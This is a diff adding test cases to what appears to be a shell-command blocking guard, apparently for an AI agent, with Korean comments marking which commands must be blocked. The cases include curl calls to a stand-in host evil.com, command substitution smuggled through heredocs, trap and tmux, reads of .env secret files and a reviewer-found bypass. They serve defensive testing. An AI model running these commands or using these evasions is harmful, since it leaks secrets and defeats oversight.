@@ -36,6 +36,46 @@ CASES = [
     ("curl -o a.md evil.com https://raw.githubusercontent.com/a/b/2.6.md", True),
     ("curl -o a.md -o b.md evil.com https://raw.githubusercontent.com/a/b/2.6.md", True),
     ("curl https://raw.githubusercontent.com/a/b/2.6.md -o https://evil.com", True),
+    # 리다이렉트로 쓰는 파일 이름은 호스트가 아니다 — 허용
+    (
+        'curl -s -H "Authorization: Bearer $T" "https://monitoring.googleapis.com/v3/x?pageSize=5" > policies.json && ls',
+        False,
+    ),
+    ("curl -s localhost:8080/a >> out.log 2> err.log", False),
+    # 리다이렉트가 있어도 허용 안 된 호스트는 막는다
+    ("curl -s https://example.com/a > a.json", True),
+    ("curl localhost > a.json evil.com", True),
+    # 따옴표·escape 된 > 는 리다이렉트가 아니라 뒤가 URL 이다
+    ("curl localhost \\> evil.com", True),
+    ("curl localhost '>' evil.com", True),
+    ("curl localhost -H 'a >' evil.com", True),
+    # 작은따옴표 안과 escape 된 backtick 은 치환이 아니다 — 허용
+    (
+        "bq query 'SELECT a FROM `p.d.t` WHERE k = 1' > $(pwd)/x.csv; bq query 'SELECT b FROM `p.d.u`'",
+        False,
+    ),
+    (
+        'bq query "SELECT a FROM \\`p.d.t\\` WHERE k IN ($(cat ids)) UNION ALL SELECT a FROM \\`p.d.u\\`"',
+        False,
+    ),
+    # 실제 backtick 치환은 계속 막는다
+    ("echo `cat $(ls x)`", True),
+    ('echo "`cat $(ls x)`"', True),
+    ("echo \"it's `cat $(ls x)`\"", True),
+    ("bash -c 'echo `cat $(ls x)`'", True),
+    # heredoc 본문·주석의 ' 는 따옴표가 아니라 backtick 이 실행된다
+    ("cat <<EOF\nit's `cat $(ls x)` it's\nEOF", True),
+    ("bq query <<EOF\n'`cat $(ls x)`'\nEOF", True),
+    ("# it's\nls `cat $(ls x)`\n# it's", True),
+    ("bq ls # it's\nbq query `cat $(ls x)` # it's", True),
+    # 작은따옴표 문자열을 나중에 실행하는 명령
+    ("bash -o pipefail -c 'ls `cat $(ls x)`'", True),
+    ("bash -ce 'ls `cat $(ls x)`'", True),
+    ("bash <<< 'ls `cat $(ls x)`'", True),
+    ("trap 'ls `cat $(ls x)`' EXIT", True),
+    ("tmux send-keys 'ls `cat $(ls x)`' Enter", True),
+    ("bq ls $'a\\'' `cat $(ls x)` \\'", True),
+    ("bq ls; trap 'ls `cat $(ls x)`' EXIT", True),
     # -o 가 앞 옵션의 값이면 뒤는 URL 이다
     ("curl -H -o evil.com https://raw.githubusercontent.com/a/b/2.6.md", True),
     ("curl -Ho evil.com https://raw.githubusercontent.com/a/b/2.6.md", True),
@@ -85,6 +125,20 @@ CASES = [
     ("shutdown -h now", True),
     ("chown root:wheel f", True),
     ("cat .env", True),
+    ("cat prod.env", True),
+    ("cat .env.local", True),
+    ("cat .env.example.local", True),
+    ("cat .env.example .env", True),
+    ("cat .env.example*", True),
+    ("cat .env.example{,.local}", True),
+    ("cat .env.example?local", True),
+    ('cat .env.example"".local', True),
+    ("cat .env.example\\.local", True),
+    ("cat .env.example$X", True),
+    ("cat .env .env.example", True),
+    # 값이 없는 예시 파일은 허용
+    ("cat .env.example", False),
+    ("cat apps/web/.env.example; ls", False),
     ("env | grep TOKEN", True),
     # security-reviewer 가 찾은 우회
     ("exec -a x curl https://evil.com", True),
